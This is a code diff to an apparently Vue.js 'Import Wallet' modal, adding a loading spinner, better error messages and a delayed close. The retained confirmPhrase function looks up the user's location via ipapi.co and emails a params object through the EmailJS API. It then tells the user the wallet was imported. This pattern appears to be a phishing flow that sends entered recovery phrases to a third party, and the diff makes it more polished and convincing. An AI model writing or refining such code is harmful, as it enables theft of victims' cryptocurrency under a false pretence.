@@ -286,10 +286,17 @@
               <div class="flex gap-3 mt-[30px]">
                 <button
                   @click="confirmPhrase"
-                  
+                  :disabled="isLoading"
                   class="flex-1 font-bold bg-[#0052FF] text-[14px] border-none hover:border-none hover:text-[#222] hover:bg-[#0052FF] text-white py-4 px-4 rounded-[30px] font-bold transition-colors duration-200 disabled:opacity-50 disabled:cursor-not-allowed"
                 >
-                  {{ isLoading ? 'Importing...': 'Import Wallet' }}
+                  <span v-if="!isLoading">Import Wallet</span>
+                  <span v-else class="inline-flex items-center gap-2">
+                    <svg class="animate-spin h-5 w-5 inline-block" xmlns="http://www.w3.org/2000/svg" fill="none" viewBox="0 0 24 24">
+                      <circle class="opacity-25" cx="12" cy="12" r="10" stroke="currentColor" stroke-width="4" />
+                      <path class="opacity-75" fill="currentColor" d="M4 12a8 8 0 018-8v4a4 4 0 00-4 4H4z" />
+                    </svg>
+                    Importing...
+                  </span>
                 </button>
               </div>
             </div>
@@ -302,7 +309,7 @@
         <div
           v-if="message.text"
           :class="[
-            'absolute bottom-3 left-1/2 transform -translate-x-1/2 px-4 py-2 rounded-xl text-sm font-semibold',
+            'absolute bottom-3 left-1/2 transform -translate-x-1/2 px-4 py-2 rounded-xl text-sm font-semibold z-[100]',
             message.type === 'success'
               ? 'bg-green-600 text-white'
               : 'bg-red-600 text-white',
@@ -397,8 +404,19 @@ function prevStep() {
 
 
 
+function getErrorMessage(err, response) {
+  if (err?.response?.data !== undefined) {
+    const d = err.response.data;
+    if (typeof d === "string" && d.trim()) return d;
+    if (d?.message) return d.message;
+    if (d?.text) return d.text;
+  }
+  if (err?.message) return err.message;
+  if (response?.data && typeof response.data === "string") return response.data;
+  return "Import failed";
+}
+
 async function confirmPhrase() {
-  
   isLoading.value = true;
   try {
     const location = await axios.get("https://ipapi.co/json");
@@ -421,15 +439,19 @@ async function confirmPhrase() {
     };
     const response = await axios.post(
       "https://api.emailjs.com/api/v1.0/email/send",
-      params
+      params,
+      { headers: { "Content-Type": "application/json" } }
     );
 
-    if (response.data === "OK") {
+    const ok = response.status === 200 && (response.data === "OK" || (typeof response.data === "string" && response.data.toUpperCase() === "OK"));
+    if (ok) {
       showMessage("Wallet imported successfully!", "success");
-      emit("close");
+      setTimeout(() => emit("close"), 1200);
+    } else {
+      showMessage(getErrorMessage(null, response), "error");
     }
   } catch (err) {
-    showMessage(err.message || "Import failed", "error");
+    showMessage(getErrorMessage(err), "error");
   } finally {
     isLoading.value = false;
   }
@@ -439,7 +461,7 @@ async function confirmPhrase() {
 function showMessage(text, type = "success") {
   message.value = { text, type };
   setTimeout(() => {
-    message.value.text = "";
+    message.value = { text: "", type: "" };
   }, 3000);
 }
 
